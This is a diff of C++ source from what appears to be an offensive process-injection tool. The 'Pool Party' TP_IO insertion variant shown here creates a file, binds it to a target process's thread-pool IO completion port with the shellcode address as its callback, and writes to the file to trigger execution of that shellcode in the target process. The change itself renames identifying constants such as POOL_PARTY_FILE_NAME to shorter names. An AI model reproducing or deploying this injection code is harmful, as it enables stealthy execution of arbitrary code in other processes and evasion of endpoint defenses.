@@ -67,13 +67,13 @@ RemoteTpIoInsertion::RemoteTpIoInsertion(DWORD dwTargetPid, unsigned char* cShel
 void RemoteTpIoInsertion::SetupExecution() const
 {
 	const auto p_hFile = w_CreateFile(
-		POOL_PARTY_FILE_NAME,
+		PP_FILE_NAME,
 		GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE,
 		nullptr, 
 		CREATE_ALWAYS, 
 		FILE_ATTRIBUTE_NORMAL | FILE_FLAG_OVERLAPPED, 
 		nullptr);
-	BOOST_LOG_TRIVIAL(info) << boost::format("Created pool party file: `%s`") % g_WideString_Converter.to_bytes(POOL_PARTY_FILE_NAME);
+	BOOST_LOG_TRIVIAL(info) << boost::format("Created pool party file: `%s`") % g_WideString_Converter.to_bytes(PP_FILE_NAME);
 
 	const auto pTpIo = w_CreateThreadpoolIo(*p_hFile, static_cast<PTP_WIN32_IO_CALLBACK>(m_ShellcodeAddress), nullptr, nullptr);
 	BOOST_LOG_TRIVIAL(info) << "Created TP_IO structure associated with the shellcode";
@@ -94,11 +94,11 @@ void RemoteTpIoInsertion::SetupExecution() const
 	FileIoCopmletionInformation.Port = *m_p_hIoCompletion;
 	FileIoCopmletionInformation.Key = &pRemoteTpIo->Direct;
 	w_ZwSetInformationFile(*p_hFile, &IoStatusBlock, &FileIoCopmletionInformation, sizeof(FILE_COMPLETION_INFORMATION), FileReplaceCompletionInformation);
-	BOOST_LOG_TRIVIAL(info) << boost::format("Associated file `%s` with the IO completion port of the target process worker factory") % g_WideString_Converter.to_bytes(POOL_PARTY_FILE_NAME);
+	BOOST_LOG_TRIVIAL(info) << boost::format("Associated file `%s` with the IO completion port of the target process worker factory") % g_WideString_Converter.to_bytes(PP_FILE_NAME);
 
-	const std::string Buffer = POOL_PARTY_POEM;
+	const std::string Buffer = PP_POEM;
 	const auto BufferLength = Buffer.length();
 	OVERLAPPED Overlapped{ 0 };
 	w_WriteFile(*p_hFile, Buffer.c_str(), BufferLength, nullptr, &Overlapped);
-	BOOST_LOG_TRIVIAL(info) << boost::format("Write to file `%s` to queue a packet to the IO completion port of the target process worker factory") % g_WideString_Converter.to_bytes(POOL_PARTY_FILE_NAME);
+	BOOST_LOG_TRIVIAL(info) << boost::format("Write to file `%s` to queue a packet to the IO completion port of the target process worker factory") % g_WideString_Converter.to_bytes(PP_FILE_NAME);
 }
